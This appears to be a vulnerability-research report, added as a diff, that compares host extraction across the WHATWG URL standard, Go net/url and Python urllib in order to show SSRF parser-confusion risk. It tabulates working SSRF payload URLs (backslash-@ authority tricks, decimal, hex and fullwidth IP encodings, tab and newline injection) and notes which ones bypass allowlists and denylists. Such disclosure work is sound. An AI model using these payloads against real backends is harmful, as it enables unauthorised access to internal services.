@@ -1,0 +1,42 @@
+URL host-extraction confusion probe — round 6
+==============================================
+Oracle: WHATWG URL Standard — WPT urltestdata.json (1119 entries) + Node 22
+built-in URL as executable cross-check (node vs WPT hostname: 7/277, all IDNA
+display-folding nits). WHATWG == what browsers and fetch()/undici actually go to.
+Under test (the parsers that gate SSRF on the backend):
+  go  net/url      (Go std; Hostname())
+  py  urllib.parse (Python std; urlsplit().hostname)
+
+On 277 http(s) success cases, host != WHATWG:
+  go net/url   : 126/277   (50 where BOTH return a non-empty but DIFFERENT host)
+  py urllib    :  77/277   (59 where both non-empty but different)
+
+SSRF / URL-confusion payloads — host each parser extracts (filter sees one,
+HTTP client goes to another):
+  input                               WHATWG(browser)     Go net/url      Python urllib
+  http://evil.com\@127.0.0.1/         evil.com            ERR             127.0.0.1   <-- filter blocks 127.0.0.1, browser hits evil.com
+  http://127.0.0.1:80\@evil.com/      127.0.0.1           ERR             evil.com    <-- filter allows evil.com, browser hits 127.0.0.1
+  http://127.0.0.1\t@evil.com/        evil.com            ERR             evil.com
+  http://127.0.0.1 @evil.com/         evil.com            ERR             evil.com
+  http://2130706433/                  127.0.0.1           2130706433      2130706433  <-- decimal IP: filter sees "2130706433", client hits 127.0.0.1
+  http://0x7f.0.0.1/                  127.0.0.1           0x7f.0.0.1      0x7f.0.0.1
+  http://0Xc0.0250.01 (fullwidth)     192.168.0.1         <raw>           <raw>
+  http://(1)(2)(7).(0).(0).(0)/       127.0.0.0           <raw circled>   <raw circled>
+  http://localhost%E3%80%82evil.com/  localhost.evil.com  localhost。evil  localhost%E3%80%82evil.com  <-- 3 different hosts
+  http://127.0.0.1%00.evil.com/       ERR                 ERR             127.0.0.1%00.evil.com
+  http:///127.0.0.1/ , http:/127.0.0.1/  127.0.0.1        (empty)         ERR
+  https://127.0.0.1\n.evil.com/       127.0.0.1.evil.com  ERR             127.0.0.1.evil.com
+IDNA: http://你好你好 -> WHATWG xn--6qqa088eba ; Go/Python keep raw unicode.
+  Fullwidth/homoglyph hosts (Go.com, ExAmPlE) folded by WHATWG, left raw by others.
+
+Impact: a backend SSRF allowlist/denylist built on Go net/url or Python urllib
+extracts a DIFFERENT host than the browser/fetch client that ultimately makes the
+request — both directions (block-bypass and allow-into-localhost). Decimal/hex/
+fullwidth/circled IP encodings and backslash/tab/newline authority tricks are the
+live vectors. Classic URL-parser-confusion SSRF, reproducible in seconds against
+the WPT suite.
+
+NOTE vs round-2 ssrfguard (rejected): that probe was about IP *classification*
+(is host private?), whose flaws were already CVE'd in `ip`/`private-ip`. THIS is
+about *parser host-extraction disagreement* (do two parsers see different hosts
+for the same string?), a distinct and under-served problem.
